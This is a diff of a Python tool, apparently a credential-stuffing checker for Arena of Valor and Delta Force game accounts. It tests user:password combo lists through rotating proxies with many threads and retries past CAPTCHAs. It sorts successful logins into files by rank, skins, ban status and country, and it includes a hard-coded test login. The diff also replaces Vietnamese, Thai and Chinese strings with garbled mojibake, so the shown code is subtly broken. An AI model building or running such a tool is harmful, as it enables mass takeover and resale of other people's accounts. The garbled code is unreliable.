     foreign_dirname = "AOV_THAILAND" if r.get('is_th_rov') else ("AOV_TAIWAN" if r.get('is_tw_aov') else "")
     _orig_save = globals().get('_save')
@@ -3975,10 +3853,10 @@ def _save_result(r: dict):
     def _save(filename: str, line: str, subdir: str = ""):
         if is_foreign_aov:
             if not subdir:
-                # Lệnh lưu mặc định (root) sẽ bị bẻ lái sang thư mục riêng của Thái/Đài
+                # Lá»‡nh lÆ°u máº·c Ä‘á»‹nh (root) sáº½ bá»‹ báº» lĂ¡i sang thÆ° má»¥c riĂªng cá»§a ThĂ¡i/ÄĂ i
                 _orig_save(filename, line, subdir=foreign_dirname)
             else:
-                # Bỏ qua các khối lệnh lưu kép (đã gắn subdir) để ngăn trùng lặp rác
+                # Bá» qua cĂ¡c khá»‘i lá»‡nh lÆ°u kĂ©p (Ä‘Ă£ gáº¯n subdir) Ä‘á»ƒ ngÄƒn trĂ¹ng láº·p rĂ¡c
                 pass
         else:
             _orig_save(filename, line, subdir=subdir)
@@ -4013,7 +3891,7 @@ def _save_result(r: dict):
                     _save("acc_fc_trang_khong_fon.txt", fc_line, subdir=subdir)
                 _save(f"{ctry}.txt", fc_line, subdir=os.path.join("acc_fc_trang_khong_fon"))
 
-        # ── Delta Force saving ──
+        # â”€â”€ Delta Force saving â”€â”€
         df_data = r.get('delta_force') or {}
         if df_data.get('df_has_data'):
             df_n = r.get('df_nickname', '') or '?'
@@ -4029,7 +3907,7 @@ def _save_result(r: dict):
         ban_raw = r.get("aov_banned", "NO")
         is_banned = _is_yes(ban_raw)
         if is_banned:
-            if tinh_trang == "Acc Trắng":
+            if tinh_trang == "Acc Tráº¯ng":
                 _save("acc_ban_trang.txt", hit_line)
                 if ctry != "UNKNOWN":
                     _save("acc_ban_trang.txt", hit_line, subdir=subdir)
@@ -4048,17 +3926,17 @@ def _save_result(r: dict):
         rank_fold_all = unicodedata.normalize("NFKD", rank_l_all).encode("ascii", "ignore").decode("ascii")
         rank_norm_all = re.sub(r"[^a-z0-9\s]", " ", rank_fold_all)
         rank_norm_all = re.sub(r"\s+", " ", rank_norm_all).strip()
-        is_dong_all = ("đồng" in rank_l_all) or ("dong" in rank_norm_all) or ("บรอนซ์" in rank_l_all) or ("bronze" in rank_l_all) or ("青銅" in rank_l_all)
-        is_bac_all = ("bạc" in rank_l_all) or ("bac" in rank_norm_all) or ("ซิลเวอร์" in rank_l_all) or ("silver" in rank_l_all) or ("白銀" in rank_l_all)
-        is_vang_all = ("vàng" in rank_l_all) or ("vang" in rank_norm_all) or ("โกลด์" in rank_l_all) or ("gold" in rank_l_all) or ("黃金" in rank_l_all)
-        is_bach_kim_all = ("bạch kim" in rank_l_all) or ("bach kim" in rank_norm_all) or bool(re.search(r"\bb\s*\.\s*kim\b", rank_l_all)) or ("แพลทินัม" in rank_l_all) or ("platinum" in rank_l_all) or ("鉑金" in rank_l_all)
+        is_dong_all = ("Ä‘á»“ng" in rank_l_all) or ("dong" in rank_norm_all) or ("à¸à¸£à¸­à¸™à¸‹à¹Œ" in rank_l_all) or ("bronze" in rank_l_all) or ("é’é…" in rank_l_all)
+        is_bac_all = ("báº¡c" in rank_l_all) or ("bac" in rank_norm_all) or ("à¸‹à¸´à¸¥à¹€à¸§à¸­à¸£à¹Œ" in rank_l_all) or ("silver" in rank_l_all) or ("ç™½é€" in rank_l_all)
+        is_vang_all = ("vĂ ng" in rank_l_all) or ("vang" in rank_norm_all) or ("à¹‚à¸à¸¥à¸”à¹Œ" in rank_l_all) or ("gold" in rank_l_all) or ("é»ƒé‡‘" in rank_l_all)
+        is_bach_kim_all = ("báº¡ch kim" in rank_l_all) or ("bach kim" in rank_norm_all) or bool(re.search(r"\bb\s*\.\s*kim\b", rank_l_all)) or ("à¹à¸à¸¥à¸—à¸´à¸™à¸±à¸¡" in rank_l_all) or ("platinum" in rank_l_all) or ("é‰‘é‡‘" in rank_l_all)
         if aov_lv_all >= 10 and (is_dong_all or is_bac_all or is_vang_all or is_bach_kim_all):
             _save("rank_dong_bac_vang_bach_kim_lv10_plus.txt", hit_line)
             if ctry != "UNKNOWN":
                 _save("rank_dong_bac_vang_bach_kim_lv10_plus.txt", hit_line, subdir=subdir)
             _save(f"{ctry}.txt", hit_line, subdir=os.path.join("rank_dong_bac_vang_bach_kim_lv10_plus"))
 
-        if tinh_trang == "Acc Trắng":
+        if tinh_trang == "Acc Tráº¯ng":
             sk_at = r.get("aov_skins") or {}
             try:
                 sss_cnt = int(sk_at.get("sss", 0) or 0)
@@ -4115,22 +3993,22 @@ def _save_result(r: dict):
             rank_norm_at = re.sub(r"[^a-z0-9\s]", " ", rank_fold_at)
             rank_norm_at = re.sub(r"\s+", " ", rank_norm_at).strip()
 
-            is_bach_kim_at = ("bạch kim" in rank_l_at) or ("bach kim" in rank_norm_at) or bool(re.search(r"\bb\s*\.\s*kim\b", rank_l_at)) or ("แพลทินัม" in rank_l_at) or ("platinum" in rank_l_at)
-            is_kim_cuong_at = ("kim cương" in rank_l_at) or ("kim cuong" in rank_norm_at) or bool(re.search(r"\bk\s*cuong\b", rank_norm_at)) or bool(re.search(r"\bk\s*\.\s*cuong\b", rank_l_at)) or ("ไดมอนด์" in rank_l_at) or ("diamond" in rank_l_at) or ("鑽石" in rank_l_at)
-            is_tinh_anh_at = ("tinh anh" in rank_norm_at) or bool(re.search(r"\bt\s*anh\b", rank_norm_at)) or bool(re.search(r"\bt\s*\.\s*anh\b", rank_l_at)) or ("คอมมานเดอร์" in rank_l_at) or ("commander" in rank_l_at) or ("星耀" in rank_l_at)
-            is_chien_tuong_at = ("chiến tướng" in rank_l_at) or ("chien tuong" in rank_norm_at) or ("ซูพรีมคอนเควอร์เรอร์" in rank_l_at) or ("supreme conqueror" in rank_l_at) or ("璀璨傳說" in rank_l_at)
+            is_bach_kim_at = ("báº¡ch kim" in rank_l_at) or ("bach kim" in rank_norm_at) or bool(re.search(r"\bb\s*\.\s*kim\b", rank_l_at)) or ("à¹à¸à¸¥à¸—à¸´à¸™à¸±à¸¡" in rank_l_at) or ("platinum" in rank_l_at)
+            is_kim_cuong_at = ("kim cÆ°Æ¡ng" in rank_l_at) or ("kim cuong" in rank_norm_at) or bool(re.search(r"\bk\s*cuong\b", rank_norm_at)) or bool(re.search(r"\bk\s*\.\s*cuong\b", rank_l_at)) or ("à¹„à¸”à¸¡à¸­à¸™à¸”à¹Œ" in rank_l_at) or ("diamond" in rank_l_at) or ("é‘½çŸ³" in rank_l_at)
+            is_tinh_anh_at = ("tinh anh" in rank_norm_at) or bool(re.search(r"\bt\s*anh\b", rank_norm_at)) or bool(re.search(r"\bt\s*\.\s*anh\b", rank_l_at)) or ("à¸„à¸­à¸¡à¸¡à¸²à¸™à¹€à¸”à¸­à¸£à¹Œ" in rank_l_at) or ("commander" in rank_l_at) or ("æ˜Ÿè€€" in rank_l_at)
+            is_chien_tuong_at = ("chiáº¿n tÆ°á»›ng" in rank_l_at) or ("chien tuong" in rank_norm_at) or ("à¸‹à¸¹à¸à¸£à¸µà¸¡à¸„à¸­à¸™à¹€à¸„à¸§à¸­à¸£à¹Œà¹€à¸£à¸­à¸£à¹Œ" in rank_l_at) or ("supreme conqueror" in rank_l_at) or ("ç’€ç’¨å‚³èªª" in rank_l_at)
             is_chien_than_at = (
-                ("chiến thần" in rank_l_at) or ("chien than" in rank_norm_at) or
-                ("thách đấu" in rank_l_at) or ("thach dau" in rank_norm_at) or
-                ("กลอเรียสรูเลอร์" in rank_l_at) or ("glorious ruler" in rank_l_at)
+                ("chiáº¿n tháº§n" in rank_l_at) or ("chien than" in rank_norm_at) or
+                ("thĂ¡ch Ä‘áº¥u" in rank_l_at) or ("thach dau" in rank_norm_at) or
+                ("à¸à¸¥à¸­à¹€à¸£à¸µà¸¢à¸ªà¸£à¸¹à¹€à¸¥à¸­à¸£à¹Œ" in rank_l_at) or ("glorious ruler" in rank_l_at)
             )
             is_master_at = (
-                ("cao thủ" in rank_l_at) or ("cao thu" in rank_l_at) or
+                ("cao thá»§" in rank_l_at) or ("cao thu" in rank_l_at) or
                 ("cao thu" in rank_norm_at) or
                 bool(re.search(r"\bmaster\b", rank_norm_at)) or
-                ("คอนเควอร์เรอร์" in rank_l_at and "ซูพรีม" not in rank_l_at) or
+                ("à¸„à¸­à¸™à¹€à¸„à¸§à¸­à¸£à¹Œà¹€à¸£à¸­à¸£à¹Œ" in rank_l_at and "à¸‹à¸¹à¸à¸£à¸µà¸¡" not in rank_l_at) or
                 ("conqueror" in rank_l_at and "supreme" not in rank_l_at) or
-                ("戰場傳說" in rank_l_at)
+                ("æˆ°å ´å‚³èªª" in rank_l_at)
             )
 
             if is_chien_tuong_at:
@@ -4197,25 +4075,25 @@ def _save_result(r: dict):
         rank_norm = re.sub(r"[^a-z0-9\s]", " ", rank_fold)
         rank_norm = re.sub(r"\s+", " ", rank_norm).strip()
         
-        is_kim_cuong = ("kim cương" in rank_l) or ("kim cuong" in rank_norm) or bool(re.search(r"\bk\s*cuong\b", rank_norm)) or bool(re.search(r"\bk\s*\.\s*cuong\b", rank_l)) or ("ไดมอนด์" in rank_l) or ("diamond" in rank_l) or ("鑽石" in rank_l)
+        is_kim_cuong = ("kim cÆ°Æ¡ng" in rank_l) or ("kim cuong" in rank_norm) or bool(re.search(r"\bk\s*cuong\b", rank_norm)) or bool(re.search(r"\bk\s*\.\s*cuong\b", rank_l)) or ("à¹„à¸”à¸¡à¸­à¸™à¸”à¹Œ" in rank_l) or ("diamond" in rank_l) or ("é‘½çŸ³" in rank_l)
         
-        is_tinh_anh = ("tinh anh" in rank_norm) or bool(re.search(r"\bt\s*anh\b", rank_norm)) or bool(re.search(r"\bt\s*\.\s*anh\b", rank_l)) or ("คอมมานเดอร์" in rank_l) or ("commander" in rank_l) or ("星耀" in rank_l)
+        is_tinh_anh = ("tinh anh" in rank_norm) or bool(re.search(r"\bt\s*anh\b", rank_norm)) or bool(re.search(r"\bt\s*\.\s*anh\b", rank_l)) or ("à¸„à¸­à¸¡à¸¡à¸²à¸™à¹€à¸”à¸­à¸£à¹Œ" in rank_l) or ("commander" in rank_l) or ("æ˜Ÿè€€" in rank_l)
         
-        is_chien_tuong = ("chiến tướng" in rank_l) or ("chien tuong" in rank_norm) or ("ซูพรีมคอนเควอร์เรอร์" in rank_l) or ("supreme conqueror" in rank_l) or ("璀璨傳說" in rank_l)
+        is_chien_tuong = ("chiáº¿n tÆ°á»›ng" in rank_l) or ("chien tuong" in rank_norm) or ("à¸‹à¸¹à¸à¸£à¸µà¸¡à¸„à¸­à¸™à¹€à¸„à¸§à¸­à¸£à¹Œà¹€à¸£à¸­à¸£à¹Œ" in rank_l) or ("supreme conqueror" in rank_l) or ("ç’€ç’¨å‚³èªª" in rank_l)
         
         is_chien_than = (
-            ("chiến thần" in rank_l) or ("chien than" in rank_norm) or
-            ("thách đấu" in rank_l) or ("thach dau" in rank_norm) or
-            ("กลอเรียสรูเลอร์" in rank_l) or ("glorious ruler" in rank_l)
+            ("chiáº¿n tháº§n" in rank_l) or ("chien than" in rank_norm) or
+            ("thĂ¡ch Ä‘áº¥u" in rank_l) or ("thach dau" in rank_norm) or
+            ("à¸à¸¥à¸­à¹€à¸£à¸µà¸¢à¸ªà¸£à¸¹à¹€à¸¥à¸­à¸£à¹Œ" in rank_l) or ("glorious ruler" in rank_l)
         )
 
         is_master = (
-            ("cao thủ" in rank_l) or ("cao thu" in rank_l) or
+            ("cao thá»§" in rank_l) or ("cao thu" in rank_l) or
             ("cao thu" in rank_norm) or
             bool(re.search(r"\bmaster\b", rank_norm)) or
-            ("คอนเควอร์เรอร์" in rank_l and "ซูพรีม" not in rank_l) or
+            ("à¸„à¸­à¸™à¹€à¸„à¸§à¸­à¸£à¹Œà¹€à¸£à¸­à¸£à¹Œ" in rank_l and "à¸‹à¸¹à¸à¸£à¸µà¸¡" not in rank_l) or
             ("conqueror" in rank_l and "supreme" not in rank_l) or
-            ("戰場傳說" in rank_l)
+            ("æˆ°å ´å‚³èªª" in rank_l)
         )
 
         if is_chien_tuong:
@@ -4238,22 +4116,6 @@ def _save_result(r: dict):
             _save("rank_cao_thu.txt", hit_line)
             if ctry != "UNKNOWN":
                 _save("rank_cao_thu.txt", hit_line, subdir=subdir)
-            # Phân loại thêm theo số sao Cao Thủ (1-50)
-            if r.get('aov_rank_stars'):
-                stars = int(r.get('aov_rank_stars') or 0)
-            else:
-                stars = _extract_master_stars(rank_raw)
-                
-            if 1 <= stars <= 50:   # Cao Thủ có 1-50 sao
-                star_file = f"rank_cao_thu_{stars}sao.txt"
-                _save(star_file, hit_line)
-                if ctry != "UNKNOWN":
-                    _save(star_file, hit_line, subdir=subdir)
-            else:
-                # Không xác định được số sao → ghi vào file chung Cao Thủ
-                _save("rank_cao_thu_unknown_sao.txt", hit_line)
-                if ctry != "UNKNOWN":
-                    _save("rank_cao_thu_unknown_sao.txt", hit_line, subdir=subdir)
             return
 
         if is_kim_cuong:
@@ -4299,7 +4161,7 @@ def _save_result(r: dict):
 
     elif status == "INVALID":
         _save("die.txt", acc_pw)
-        # ── Tạch acc: phân loại theo sò + nước ──
+        # â”€â”€ Táº¡ch acc: phĂ¢n loáº¡i theo sĂ² + nÆ°á»›c â”€â”€
         ctry = (r.get("country") or "").strip().upper() or "UNKNOWN"
         ctry = re.sub(r"[^A-Z0-9_ -]+", "", ctry).strip().replace(" ", "_") or "UNKNOWN"
         try:
@@ -4340,7 +4202,7 @@ def _save_result(r: dict):
             if so > 0:
                 _save(f"{ctry}.txt", tach_line, subdir=os.path.join("tach_acc_so_country"))
 
-# ── Main ──────────────────────────────────────────────────────────────────────
+# â”€â”€ Main â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
 def cli_main():
     global _QUIET_BULK
     _print_banner()
@@ -4354,7 +4216,7 @@ def cli_main():
     if test_login:
         account = input("Account: ").strip()
         password = input("Password: ").strip()
-        use_proxy = input("Proxy file (Enter để bỏ qua): ").strip()
+        use_proxy = input("Proxy file (Enter Ä‘á»ƒ bá» qua): ").strip()
         proxy = None
         if use_proxy:
             proxy_path = use_proxy if os.path.isfile(use_proxy) else os.path.join("combo", use_proxy)
@@ -4368,16 +4230,16 @@ def cli_main():
         return
 
     if not args:
-        print("Chọn chức năng:")
+        print("Chá»n chá»©c nÄƒng:")
         print("1. Test login bug (tommy199999999:quang098)")
         print("2. Check combo file")
-        mode = input("Nhập số (mặc định 2): ").strip() or "2"
+        mode = input("Nháº­p sá»‘ (máº·c Ä‘á»‹nh 2): ").strip() or "2"
 
         if mode == "1":
             account = "tommy199999999"
             password = "quang098"
-            print(f"Đang test login bug với {account}:{password}")
-            use_proxy = input("Proxy file (Enter để bỏ qua): ").strip()
+            print(f"Äang test login bug vá»›i {account}:{password}")
+            use_proxy = input("Proxy file (Enter Ä‘á»ƒ bá» qua): ").strip()
             proxy = None
             if use_proxy:
                 proxy_path = use_proxy if os.path.isfile(use_proxy) else os.path.join("combo", use_proxy)
@@ -4396,19 +4258,19 @@ def cli_main():
         files = [f for f in os.listdir("combo") if f.lower().endswith(".txt")]
         files.sort()
         if not files:
-            print("Không có file .txt trong thư mục combo/")
+            print("KhĂ´ng cĂ³ file .txt trong thÆ° má»¥c combo/")
             return
-        print("Chọn file combo:")
+        print("Chá»n file combo:")
         for i, f in enumerate(files, 1):
             print(f"{i}. {f}")
         while True:
-            c = input("Nhập số: ").strip()
+            c = input("Nháº­p sá»‘: ").strip()
             if c.isdigit() and 1 <= int(c) <= len(files):
                 break
         combo_arg = os.path.join("combo", files[int(c) - 1])
-        t = input("Threads (mặc định 5): ").strip()
+        t = input("Threads (máº·c Ä‘á»‹nh 5): ").strip()
         threads = int(t) if t.isdigit() and int(t) > 0 else 5
-        proxy_in = input("Proxy file (Enter để bỏ qua): ").strip()
+        proxy_in = input("Proxy file (Enter Ä‘á»ƒ bá» qua): ").strip()
         if proxy_in:
             proxy_file = proxy_in if os.path.isfile(proxy_in) else os.path.join("combo", proxy_in)
             args = [combo_arg, str(threads), proxy_file] if os.path.isfile(proxy_file) else [combo_arg, str(threads)]
@@ -4436,15 +4298,15 @@ def cli_main():
         if proxy_file:
             load_proxies(proxy_file)
             print(f"Loaded {len(_proxy_list)} proxies from {proxy_file}")
-            print(_c(C.YELLOW, "Đang kiểm tra proxy..."))
+            print(_c(C.YELLOW, "Äang kiá»ƒm tra proxy..."))
             validate_proxies(print_fn=print)
 
         combos = load_combos(combo_file)
         
-        # ── Lọc bỏ acc đã có trong thư mục res/ ─────────────────────────────
+        # â”€â”€ Lá»c bá» acc Ä‘Ă£ cĂ³ trong thÆ° má»¥c res/ â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
         _existing_combos = set()
         if os.path.isdir("res"):
-            print(_c(C.YELLOW, "Đang quét các file trong res/ để lọc trùng lặp..."))
+            print(_c(C.YELLOW, "Äang quĂ©t cĂ¡c file trong res/ Ä‘á»ƒ lá»c trĂ¹ng láº·p..."))
             for root, dirs, files in os.walk("res"):
                 for f in files:
                     if f.lower().endswith(".txt"):
@@ -4463,13 +4325,13 @@ def cli_main():
         combos = [(u, p) for (u, p) in combos if f"{u}:{p}" not in _existing_combos]
         filtered = original_size - len(combos)
         if filtered > 0:
-            print(_c(C.GREEN, f"Đã lọc bỏ {filtered} acc đã tồn tại trong res/"))
+            print(_c(C.GREEN, f"ÄĂ£ lá»c bá» {filtered} acc Ä‘Ă£ tá»“n táº¡i trong res/"))
         
         total = len(combos)
         if total == 0:
-            print(_c(C.RED, "Không còn acc nào mới để check."))
+            print(_c(C.RED, "KhĂ´ng cĂ²n acc nĂ o má»›i Ä‘á»ƒ check."))
             return
-        # ───────────────────────────────────────────────────────────────────────
+        # â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
 
         print(f"Loaded {total} combos | threads={threads}")
         if threads > 500:
@@ -4501,15 +4363,15 @@ def cli_main():
                 # Retry on transient errors: ERROR, TIMEOUT, MISS, CAPTCHA, PROXY_FAIL
                 if (r['status'] in ('ERROR', 'TIMEOUT', 'MISS', 'CAPTCHA', 'PROXY_FAIL')) and not is_skip_miss:
                     if attempt < 5:
-                        time.sleep(0.5)  # Nghỉ 0.5s trước khi retry
+                        time.sleep(0.5)  # Nghá»‰ 0.5s trÆ°á»›c khi retry
                         continue
-                break  # Thành công, Sai pass, hoặc hết 6 lần -> thoát vòng lặp
+                break  # ThĂ nh cĂ´ng, Sai pass, hoáº·c háº¿t 6 láº§n -> thoĂ¡t vĂ²ng láº·p
                 
             with hits_lock:
                 _stats['done'] += 1
                 if r['status'] == 'HIT':
                     _stats['hits'] += 1
-                    if _derive_tinh_trang(r) == 'Acc Trắng':
+                    if _derive_tinh_trang(r) == 'Acc Tráº¯ng':
                         _stats['white_hits'] += 1
                         try:
                             _stats['white_shells'] += int(r.get('shells', 0) or 0)
@@ -4534,10 +4396,10 @@ def cli_main():
         white_hits_total = _stats.get('white_hits', 0)
         white_shells_total = _stats.get('white_shells', 0)
         print()
-        print(_c(C.CYAN + C.BOLD, f"\n{'═'*50}"))
-        print(_c(C.GREEN + C.BOLD, f"  ✔  DONE: {hits_total} HIT / {total} accounts  →  res/"))
-        print(_c(C.YELLOW + C.BOLD, f"  ✔  ACC TRẮNG: {white_hits_total} | TỔNG SÒ ACC TRẮNG: {white_shells_total}"))
-        print(_c(C.CYAN + C.BOLD, f"{'═'*50}"))
+        print(_c(C.CYAN + C.BOLD, f"\n{'â•'*50}"))
+        print(_c(C.GREEN + C.BOLD, f"  âœ”  DONE: {hits_total} HIT / {total} accounts  â†’  res/"))
+        print(_c(C.YELLOW + C.BOLD, f"  âœ”  ACC TRáº®NG: {white_hits_total} | Tá»”NG SĂ’ ACC TRáº®NG: {white_shells_total}"))
+        print(_c(C.CYAN + C.BOLD, f"{'â•'*50}"))
         return
 
     # Single check mode
